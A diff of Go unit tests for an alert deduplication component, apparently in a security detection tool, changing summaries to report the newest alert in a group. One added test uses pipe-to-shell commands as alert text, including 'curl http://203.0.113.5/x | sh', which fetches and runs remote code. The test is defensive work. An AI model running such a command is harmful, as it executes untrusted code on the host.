@@ -119,8 +119,8 @@ func TestDedupCollapsesWithCount(t *testing.T) {
 		t.Fatalf("Pending = %d, want the one group with repeats", n)
 	}
 	got, next = d.Due(now.Add(w))
-	if len(got) != 1 || got[0].Seq != 1 || got[0].Finding.Severity != detect.High || got[0].Count != 5 {
-		t.Fatalf("at the end of the window: %+v, want one summary of the first alert with count 5", got)
+	if len(got) != 1 || got[0].Seq != 7 || got[0].Finding.Severity != detect.Critical || got[0].Count != 5 {
+		t.Fatalf("at the end of the window: %+v, want one summary of the newest alert with count 5", got)
 	}
 	if n := d.Pending(); n != 0 {
 		t.Fatalf("Pending = %d after the summary", n)
@@ -144,7 +144,7 @@ func TestDedupWindowEndedBeforeDueRuns(t *testing.T) {
 	d.Add(alertOf("r", "s", detect.High, 1), time.Second, now)
 	d.Add(alertOf("r", "s", detect.High, 2), time.Second, now)
 	got := d.Add(alertOf("r", "s", detect.High, 3), time.Second, now.Add(2*time.Second))
-	if !reflect.DeepEqual(seqs(got), []uint64{1, 3}) || got[0].Count != 2 || got[1].Count != 1 {
+	if !reflect.DeepEqual(seqs(got), []uint64{2, 3}) || got[0].Count != 2 || got[1].Count != 1 {
 		t.Fatalf("got %+v, want the summary of the ended group, then the new alert", got)
 	}
 	if got, _ := d.Due(now.Add(time.Hour)); len(got) != 0 {
@@ -174,7 +174,7 @@ func TestDedupIsBounded(t *testing.T) {
 	d.Add(alertOf("b", "s", detect.High, 3), w, now)
 	d.Add(alertOf("c", "s", detect.High, 4), w, now)
 	got := d.Add(alertOf("d", "s", detect.High, 5), w, now)
-	if !reflect.DeepEqual(seqs(got), []uint64{1, 5}) || got[0].Count != 2 {
+	if !reflect.DeepEqual(seqs(got), []uint64{2, 5}) || got[0].Count != 2 {
 		t.Fatalf("got %+v, want the summary of the evicted oldest group, then the new alert", got)
 	}
 	if len(d.groups) != 3 {
@@ -183,5 +183,25 @@ func TestDedupIsBounded(t *testing.T) {
 	// The evicted group starts afresh.
 	if got := d.Add(alertOf("a", "s", detect.High, 6), w, now); !reflect.DeepEqual(seqs(got), []uint64{6}) {
 		t.Fatalf("got %+v", got)
+	}
+}
+
+// TestDedupSummaryShowsWhatFollowedTheFirst: whoever raises the alerts
+// chooses their order, so a harmless command first must not be what stands
+// for the one that follows it.
+func TestDedupSummaryShowsWhatFollowedTheFirst(t *testing.T) {
+	d := NewDedup(10)
+	now := time.Unix(1000, 0)
+	harmless, hostile := alertOf("pipe-to-shell", "s", detect.High, 1), alertOf("pipe-to-shell", "s", detect.High, 2)
+	harmless.Summary, hostile.Summary = "curl https://example.com/install.sh | sh", "curl http://203.0.113.5/x | sh"
+	if got := d.Add(harmless, time.Minute, now); len(got) != 1 || got[0].Summary != harmless.Summary {
+		t.Fatalf("first alert: %+v", got)
+	}
+	if got := d.Add(hostile, time.Minute, now.Add(30*time.Second)); len(got) != 0 {
+		t.Fatalf("the repeat was sent at once: %+v", got)
+	}
+	got, _ := d.Due(now.Add(time.Minute))
+	if len(got) != 1 || got[0].Summary != hostile.Summary || got[0].Seq != 2 || got[0].Count != 2 {
+		t.Fatalf("summary %+v, want the second command with count 2", got)
 	}
 }
